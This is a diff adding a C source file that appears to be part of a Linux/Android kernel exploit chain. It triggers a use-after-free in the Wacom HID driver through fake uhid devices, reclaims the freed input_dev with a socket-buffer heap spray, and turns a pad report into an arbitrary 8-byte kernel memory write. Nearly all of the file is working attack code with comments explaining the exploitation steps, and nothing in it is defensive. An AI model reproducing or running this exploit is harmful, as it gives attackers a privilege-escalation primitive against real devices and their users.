@@ -1,0 +1,571 @@
+/*
+ * The UAF bootstrap and the single 8-byte store.
+ *
+ * When the sibling touch input_dev is freed, the pad keeps calling
+ * input_event(shared->touch_input, EV_SW, SW_MUTE_DEVICE, v).  Reclaiming the
+ * freed slot (kmalloc-2k) with an skb payload gives a fake input_dev:
+ *
+ *   input_event(D, EV_SW, SW_MUTE_DEVICE, v)
+ *     -> input_handle_event(D, ...)      evbit / sw state gate
+ *     -> input_event_dispose(D, ...)
+ *     -> D->vals[D->num_vals++] = the 8-byte input_value
+ *
+ * D->vals is an arbitrary kernel pointer, so a fixed 8-byte store lands
+ * wherever it points.  Two word shapes are useful:
+ *
+ *   switch word  05 00 0e 00 00 00 00 00   {EV_SW, SW_MUTE_DEVICE, 0}
+ *   zero word    00 00 00 00 00 00 00 00   EV_SYN/SYN_REPORT flush
+ *
+ * For the zero word the sw[] state bit is left clear so the switch event is
+ * dropped by the state check and input_sync()'s SYN_REPORT supplies eight
+ * clean zero bytes.
+ *
+ * The order of operations is load-bearing and comes from the proven 6.18
+ * chain:
+ *
+ *   1. create the pair and hold the touch evdev open
+ *   2. destroy the uhid touch device (the input_dev survives our reference)
+ *   3. settle, then close our fd: the last reference kfrees on this CPU
+ *   4. spray the fake input_dev and WAIT FOR THE ORACLE
+ *   5. only then fire the pad report
+ *
+ * Step 4 is the fix for the previous port.  Firing without proof calls
+ * input_event() on an unowned object and is what broke applications on the
+ * device.
+ */
+#include "wacom.h"
+
+static int spray_fd[SPRAY_PAIRS][2];
+
+static int g_pad_fd = -1;
+static unsigned long long g_armed_dev;
+
+int spray_setup(void)
+{
+    int rcv = 1 << 20;
+
+    for (int i = 0; i < SPRAY_PAIRS; i++) {
+        spray_fd[i][0] = spray_fd[i][1] = -1;
+        if (socketpair(AF_UNIX, SOCK_STREAM, 0, spray_fd[i]) < 0)
+            return -1;
+        for (int e = 0; e < 2; e++) {
+            (void)setsockopt(spray_fd[i][e], SOL_SOCKET, SO_RCVBUF, &rcv, sizeof(rcv));
+            (void)setsockopt(spray_fd[i][e], SOL_SOCKET, SO_SNDBUF, &rcv, sizeof(rcv));
+        }
+    }
+    return 0;
+}
+
+void spray_release(void)
+{
+    for (int i = 0; i < SPRAY_PAIRS; i++) {
+        if (spray_fd[i][0] >= 0)
+            close(spray_fd[i][0]);
+        if (spray_fd[i][1] >= 0)
+            close(spray_fd[i][1]);
+        spray_fd[i][0] = spray_fd[i][1] = -1;
+    }
+}
+
+/* ------------------------------------------------------------------ */
+/* uhid transport                                                      */
+
+static int uhid_open(void)
+{
+    return open("/dev/uhid", O_RDWR | O_CLOEXEC | O_NONBLOCK);
+}
+
+static int uhid_create(int fd, const char *name, const char *phys,
+                       unsigned product, const unsigned char *rdesc, size_t rlen)
+{
+    static struct uhid_event ev;
+
+    memset(&ev, 0, sizeof(ev));
+    ev.type = UHID_CREATE2;
+    snprintf((char *)ev.u.create2.name, sizeof(ev.u.create2.name), "%s", name);
+    snprintf((char *)ev.u.create2.phys, sizeof(ev.u.create2.phys), "%s", phys);
+    snprintf((char *)ev.u.create2.uniq, sizeof(ev.u.create2.uniq), "%s", name);
+    memcpy(ev.u.create2.rd_data, rdesc, rlen);
+    ev.u.create2.rd_size = (unsigned short)rlen;
+    ev.u.create2.bus = BUS_USB;
+    ev.u.create2.vendor = WACOM_VID;
+    ev.u.create2.product = (unsigned short)product;
+    return write(fd, &ev, sizeof(ev)) < 0 ? -1 : 0;
+}
+
+int uhid_destroy(int fd)
+{
+    static struct uhid_event ev;
+
+    memset(&ev, 0, sizeof(ev));
+    ev.type = UHID_DESTROY;
+    return write(fd, &ev, sizeof(ev)) < 0 ? -1 : 0;
+}
+
+/* Drain the uhid out-queue and answer the reports the driver asks for.  A
+ * create2 request that is never pumped can time out inside the driver. */
+static void uhid_pump(int fd, long ms)
+{
+    long deadline = now_ms() + ms;
+
+    while (now_ms() < deadline) {
+        struct uhid_event ev, rep;
+        ssize_t n;
+
+        n = read(fd, &ev, sizeof(ev));
+        if (n < 0 && (errno == EAGAIN || errno == EWOULDBLOCK)) {
+            usleep(5000);
+            continue;
+        }
+        if (n <= 0)
+            continue;
+        if (ev.type == UHID_GET_REPORT) {
+            memset(&rep, 0, sizeof(rep));
+            rep.type = UHID_GET_REPORT_REPLY;
+            rep.u.get_report_reply.id = ev.u.get_report.id;
+            (void)write(fd, &rep, sizeof(rep));
+        } else if (ev.type == UHID_SET_REPORT) {
+            memset(&rep, 0, sizeof(rep));
+            rep.type = UHID_SET_REPORT_REPLY;
+            rep.u.set_report_reply.id = ev.u.set_report.id;
+            (void)write(fd, &rep, sizeof(rep));
+        }
+    }
+}
+
+/* ------------------------------------------------------------------ */
+/* report descriptors                                                  */
+
+/* Touch half: standard single-contact digitizer with InRange + TipSwitch. */
+static const unsigned char RDESC_TOUCH[] = {
+    0x05, 0x0d, 0x09, 0x04, 0xa1, 0x01, 0x85, 0x01,
+    0x05, 0x0d, 0x09, 0x22, 0xa1, 0x00,
+    0x09, 0x42, 0x15, 0x00, 0x25, 0x01, 0x75, 0x01, 0x95, 0x01, 0x81, 0x02,
+    0x09, 0x32, 0x15, 0x00, 0x25, 0x01, 0x75, 0x01, 0x95, 0x01, 0x81, 0x02,
+    0x05, 0x01, 0x09, 0x30,
+    0x16, 0x01, 0x00, 0x26, 0xff, 0x7f,
+    0x75, 0x10, 0x95, 0x01, 0x81, 0x02,
+    0x09, 0x31, 0x26, 0xff, 0x7f, 0x75, 0x10, 0x95, 0x01, 0x81, 0x02,
+    0xc0,
+    0x05, 0x0d, 0x09, 0x39, 0xa1, 0x00,
+    0x06, 0x0d, 0xff, 0x0a, 0x81, 0x09,
+    0x15, 0x00, 0x25, 0x01, 0x75, 0x01, 0x95, 0x01, 0x81, 0x02,
+    0xc0, 0xc0
+};
+
+/* Pad half: report 0x02 byte 0x02 carries TOUCHONOFF (0x0dff0986), the usage
+ * wacom_wac_pad_event() maps onto shared->is_touch_on, which is what drives
+ * the EV_SW/SW_MUTE_DEVICE report at shared->touch_input. */
+static const unsigned char RDESC_PAD[] = {
+    0x05, 0x0d, 0x09, 0x39, 0xa1, 0x01, 0x85, 0x02,
+    0x05, 0x0d, 0x09, 0x20, 0xa1, 0x02,
+    0x05, 0x0d, 0x09, 0x39, 0xa1, 0x00,
+    0x06, 0x0d, 0xff, 0x0a, 0x86, 0x09,
+    0x15, 0x00, 0x25, 0x01, 0x75, 0x01, 0x95, 0x01, 0x81, 0x02,
+    0x06, 0x0d, 0xff, 0x0a, 0x54, 0x04,
+    0x15, 0x00, 0x25, 0x01, 0x75, 0x01, 0x95, 0x01, 0x81, 0x02,
+    0xc0, 0xc0, 0xc0
+};
+
+/* ------------------------------------------------------------------ */
+/* evdev nodes                                                         */
+
+static int list_events(char names[][16], int max)
+{
+    DIR *d = opendir("/dev/input");
+    struct dirent *e;
+    int n = 0;
+
+    if (!d)
+        return 0;
+    while ((e = readdir(d)) && n < max) {
+        if (!strncmp(e->d_name, "event", 5))
+            snprintf(names[n++], 16, "%s", e->d_name);
+    }
+    closedir(d);
+    return n;
+}
+
+/*
+ * Find OUR touch node.
+ *
+ * Matching on the uhid name cannot work: the wacom driver sets the input_dev
+ * name itself.  Both halves share PAIR_PHYS, so phys alone can return the pad.
+ *
+ * The reference chain (realcred) uses the driver's own names -- the touch half
+ * is "... Finger" -- and falls back to the fresh node with the lowest event
+ * number.  The touch device is created first, so its node is always the lower
+ * one; that fallback is deterministic, not a guess.
+ *
+ * `before` must be the snapshot taken BEFORE the uhid device was created, not
+ * one taken inside this function: the kworker can publish the node within a
+ * millisecond of the create, and a later baseline would contain it and hide it.
+ * That is why find_touch_node takes the baseline as an argument.
+ */
+int find_touch_node(const char before[][16], int nbefore,
+                    char *out, size_t outsz, long timeout_ms)
+{
+    long deadline = now_ms() + timeout_ms;
+
+    while (now_ms() < deadline) {
+        char cur[128][16], fresh[128][16];
+        int n = list_events(cur, 128), m = 0;
+        char first_path[64] = "";
+
+        for (int i = 0; i < n; i++) {
+            int seen = 0;
+
+            for (int j = 0; j < nbefore; j++)
+                if (!strcmp(cur[i], before[j])) {
+                    seen = 1;
+                    break;
+                }
+            if (!seen && m < 128)
+                snprintf(fresh[m++], 16, "%s", cur[i]);
+        }
+        /* Ascending event number, so the touch half (created first) wins. */
+        for (int i = 0; i < m; i++)
+            for (int j = i + 1; j < m; j++)
+                if (atoi(fresh[j] + 5) < atoi(fresh[i] + 5)) {
+                    char t[16];
+
+                    snprintf(t, sizeof(t), "%s", fresh[i]);
+                    snprintf(fresh[i], sizeof(fresh[i]), "%s", fresh[j]);
+                    snprintf(fresh[j], sizeof(fresh[j]), "%s", t);
+                }
+        for (int i = 0; i < m; i++) {
+            char path[64], phys[64] = "", name[64] = "";
+            int fd;
+
+            snprintf(path, sizeof(path), "/dev/input/%s", fresh[i]);
+            fd = open(path, O_RDONLY | O_NONBLOCK | O_CLOEXEC);
+            if (fd < 0)
+                continue;
+            (void)ioctl(fd, EVIOCGPHYS(sizeof(phys) - 1), phys);
+            (void)ioctl(fd, EVIOCGNAME(sizeof(name) - 1), name);
+            close(fd);
+            if (strcmp(phys, PAIR_PHYS) != 0)
+                continue;
+            if (!first_path[0])
+                snprintf(first_path, sizeof(first_path), "%s", path);
+            if (strstr(name, "Finger") || strstr(name, "touch")) {
+                snprintf(out, outsz, "%s", path);
+                return 0;
+            }
+        }
+        if (first_path[0]) {
+            snprintf(out, outsz, "%s", first_path);
+            return 0;
+        }
+        usleep(10000);
+    }
+    return -1;
+}
+
+int touch_hold(const char *node)
+{
+    int fd = open(node, O_RDONLY | O_NONBLOCK | O_CLOEXEC);
+
+    if (fd < 0) {
+        wlog("[!] touch hold: cannot open %s errno=%d\n", node, errno);
+        return -1;
+    }
+    return fd;
+}
+
+int wacom_pad_mute(int pad_fd)
+{
+    static struct uhid_event ev;
+
+    memset(&ev, 0, sizeof(ev));
+    ev.type = UHID_INPUT2;
+    ev.u.input2.size = 2;
+    ev.u.input2.data[0] = 0x02;
+    ev.u.input2.data[1] = 0x02;
+    return write(pad_fd, &ev, sizeof(ev)) < 0 ? -1 : 0;
+}
+
+/*
+ * Create the touch half, wait until it is bound, and return its evdev node.
+ *
+ * The touch device must be created first: wacom_set_shared_values() caches the
+ * sibling pointer in the pad only when the touch half is already registered.
+ *
+ * This is deliberately separate from the pad create.  The oracle collects the
+ * touch input_dev out of a trace window, and the window must not also contain
+ * the pad's own 1616-byte input_dev: that would add a candidate which is never
+ * freed.  It would still be harmless (only a candidate the spray owns is
+ * accepted, and the pad is never freed), but a clean window keeps the
+ * candidate set to the one object this chain actually frees.
+ */
+int wacom_touch_create(int *touch_fd, char *touch_node, size_t node_sz)
+{
+    char before[128][16];
+    int nbefore;
+    int t = uhid_open();
+
+    if (t < 0)
+        return -1;
+    nbefore = list_events(before, 128);
+    if (uhid_create(t, NAME_TOUCH, PAIR_PHYS, 0x1101, RDESC_TOUCH,
+                    sizeof(RDESC_TOUCH)) < 0) {
+        wlog("[!] uhid: touch create failed errno=%d\n", errno);
+        close(t);
+        return -1;
+    }
+    /*
+     * The evdev node appearing is proof the kworker already ran: the chain
+     * UHID_CREATE2 -> uhid_device_add_worker -> hid_add_device -> wacom_probe
+     * -> wacom_register_inputs -> input_register_device -> evdev_connect must
+     * finish, on the already-allocated input_dev, before /dev/input/eventN
+     * exists.  Waiting on the node therefore also orders the 1616/2048
+     * allocation into the trace window that is open around this call.
+     */
+    uhid_pump(t, 100);
+    if (find_touch_node(before, nbefore, touch_node, node_sz, PAIR_BIND_MS) != 0) {
+        wlog("[!] uhid: touch node did not appear (driver didn't bind)\n");
+        uhid_destroy(t);
+        close(t);
+        return -1;
+    }
+    *touch_fd = t;
+    return 0;
+}
+
+/* Create the pad half.  It must come after the touch (see above) and before
+ * the report that drives shared->touch_input. */
+int wacom_pad_create(int *pad_fd)
+{
+    char before[128][16], node[300];
+    int nbefore;
+    int p = uhid_open();
+
+    if (p < 0)
+        return -1;
+    nbefore = list_events(before, 128);
+    if (uhid_create(p, NAME_PAD, PAIR_PHYS, 0x1102, RDESC_PAD,
+                    sizeof(RDESC_PAD)) < 0) {
+        wlog("[!] uhid: pad create failed errno=%d\n", errno);
+        close(p);
+        return -1;
+    }
+    uhid_pump(p, 100);
+    /* Waiting for the pad node is belt-and-braces: the pad's input_dev is
+     * registered through the same work path, and the report is useless until
+     * it exists. */
+    if (find_touch_node(before, nbefore, node, sizeof(node), PAIR_BIND_MS) != 0)
+        wlog("[*] uhid: pad node not seen; continuing\n");
+    *pad_fd = p;
+    return 0;
+}
+
+/* ------------------------------------------------------------------ */
+/* the store                                                           */
+
+static void build_fake_dev(unsigned char *buf, size_t len,
+                           unsigned long long vals_target, int syn_zero)
+{
+    unsigned long long evbit = syn_zero ? 0x21ULL : 0x20ULL; /* EV_SYN|EV_SW */
+    unsigned long long swbit = 1ULL << 14;                   /* SW_MUTE_DEVICE */
+    unsigned sw_state = 1U << 14;
+    unsigned num_vals = 0;
+    unsigned max_vals = 0x1000;   /* no early flush */
+    unsigned long long vals = vals_target;
+
+    memset(buf, 0, len);
+    memcpy(buf + IDEV_EVBIT, &evbit, 8);
+    memcpy(buf + IDEV_SWBIT, &swbit, 8);
+    if (!syn_zero)
+        memcpy(buf + IDEV_SW, &sw_state, 8);
+    memcpy(buf + IDEV_NUM_VALS, &num_vals, 4);
+    memcpy(buf + IDEV_MAX_VALS, &max_vals, 4);
+    memcpy(buf + IDEV_VALS, &vals, 8);
+    /* event@IDEV_EVENT and grab@IDEV_GRAB stay NULL. */
+}
+
+/* Push `count` skb-sized chunks across the allowed CPUs. */
+static void spray_fire(unsigned long long vals_target, int syn_zero, int count)
+{
+    unsigned char *buf = malloc(SPRAY_LEN);
+    cpu_set_t saved, one;
+    int per_cpu;
+
+    if (!buf)
+        return;
+    build_fake_dev(buf, SPRAY_LEN, vals_target, syn_zero);
+    if (sched_getaffinity(0, sizeof(saved), &saved) < 0) {
+        free(buf);
+        return;
+    }
+    per_cpu = count / 8 > 0 ? count / 8 : 1;
+    for (int c = 0; c < 8; c++) {
+        if (!CPU_ISSET(c, &saved))
+            continue;
+        CPU_ZERO(&one);
+        CPU_SET(c, &one);
+        (void)sched_setaffinity(0, sizeof(one), &one);
+        for (int i = 0; i < per_cpu; i++) {
+            int p = i % SPRAY_PAIRS;
+
+            if (write(spray_fd[p][0], buf, SPRAY_LEN) != (ssize_t)SPRAY_LEN)
+                break;
+        }
+    }
+    (void)sched_setaffinity(0, sizeof(saved), &saved);
+    free(buf);
+}
+
+/*
+ * Arm one store.
+ *
+ * Returns the touch input_dev pointer on success and 0 when the reclaim could
+ * not be proved.  On 0 the caller must not fire and must treat the run as
+ * lost: the pair is already torn down here.
+ */
+unsigned long long uaf_arm(unsigned long long target, int syn_zero, int spray_count)
+{
+    int touch_fd = -1, pad_fd = -1, ev_fd = -1;
+    char node[300];
+    unsigned long long cands[MAX_DEV_CANDS];
+    unsigned long long dev = 0;
+    unsigned char *raw = malloc(4u << 20);
+    int ncand = 0;
+
+    if (!raw) {
+        wlog("[!] uaf: out of memory\n");
+        return 0;
+    }
+    if (spray_setup() != 0) {
+        wlog("[!] uaf: socketpair failed\n");
+        free(raw);
+        return 0;
+    }
+    /* Every allocation, the free and the reclaim must happen on the CPU whose
+     * per-CPU trace buffer is read back below. */
+    pin_cpu(0);
+    trace_start();
+    if (wacom_touch_create(&touch_fd, node, sizeof(node)) != 0)
+        goto traced;
+    trace_stop();
+    {
+        long n = trace_read_all(raw, 4u << 20);
+
+        if (n > 0)
+            ncand = oracle_find_cands(raw, (size_t)n, cands, MAX_DEV_CANDS);
+        if (ncand == 0) {
+            wlog("[!] uaf: no input_dev allocation in the touch window\n");
+            goto out;
+        }
+    }
+    wlog("[*] uaf: %d input_dev candidate(s), touch node %s\n", ncand, node);
+
+    /* The pad is created after the capture so its own input_dev cannot enter
+     * the candidate set.  It must exist before the report. */
+    if (wacom_pad_create(&pad_fd) != 0)
+        goto out;
+
+    ev_fd = touch_hold(node);
+    if (ev_fd < 0)
+        goto out;
+
+    /* Dangling-but-alive: the pad keeps this pointer, we keep the object. */
+    if (uhid_destroy(touch_fd) != 0) {
+        wlog("[!] uaf: touch destroy failed errno=%d\n", errno);
+        goto out;
+    }
+    close(touch_fd);
+    touch_fd = -1;
+
+    /* Let InputReader drop its own reference so ours is the last one. */
+    usleep(150000);
+    close(ev_fd);
+    ev_fd = -1;                      /* kfree(input_dev) on this CPU */
+
+    trace_start();
+    spray_fire(target, syn_zero, spray_count);
+    usleep(20000);
+    trace_stop();
+    {
+        long n = trace_read_all(raw, 4u << 20);
+
+        if (n > 0)
+            dev = oracle_find_reclaimed(raw, (size_t)n, cands, ncand);
+    }
+    if (!dev) {
+        wlog("[!] uaf: reclaim NOT confirmed (%d candidate(s)); not firing\n", ncand);
+        goto out;
+    }
+    /*
+     * The spray sockets stay open.  They are the only thing keeping the fake
+     * input_dev alive: closing them frees the skbs and hands the slot back to
+     * the allocator, so the pad report would then run on freed memory -- the
+     * exact bug this port exists to avoid.  uaf_disarm() closes them, and
+     * write_store() only reaches it after the report.
+     */
+    g_pad_fd = pad_fd;
+    g_armed_dev = dev;
+    pad_fd = -1;                     /* ownership moves to uaf_fire */
+    free(raw);
+    return dev;
+
+traced:
+    /* wacom_touch_create failed after trace_start(); tracing must not be left
+     * running. */
+    trace_stop();
+out:
+    if (ev_fd >= 0)
+        close(ev_fd);
+    if (touch_fd >= 0) {
+        uhid_destroy(touch_fd);
+        close(touch_fd);
+    }
+    if (pad_fd >= 0) {
+        uhid_destroy(pad_fd);
+        close(pad_fd);
+    }
+    spray_release();
+    free(raw);
+    return 0;
+}
+
+int uaf_fire(void)
+{
+    int rc;
+
+    if (g_pad_fd < 0 || !g_armed_dev)
+        return -1;
+    rc = wacom_pad_mute(g_pad_fd);
+    usleep(30000);
+    return rc;
+}
+
+void uaf_disarm(void)
+{
+    if (g_pad_fd >= 0) {
+        uhid_destroy(g_pad_fd);
+        close(g_pad_fd);
+    }
+    g_pad_fd = -1;
+    g_armed_dev = 0;
+    /* Only now may the skbs be released: the report has already been sent. */
+    spray_release();
+}
+
+/* One complete store.  The pad report is only sent after the oracle proved the
+ * spray owns the freed slot, which is the difference from the broken port. */
+int write_store(unsigned long long target, int syn_zero, int spray_count)
+{
+    if (target == 0) {
+        wlog("[!] write: null target\n");
+        return -1;
+    }
+    if (!uaf_arm(target, syn_zero, spray_count))
+        return -1;
+    if (uaf_fire() != 0) {
+        wlog("[!] write: pad report failed errno=%d\n", errno);
+        uaf_disarm();
+        return -1;
+    }
+    uaf_disarm();
+    return 0;
+}
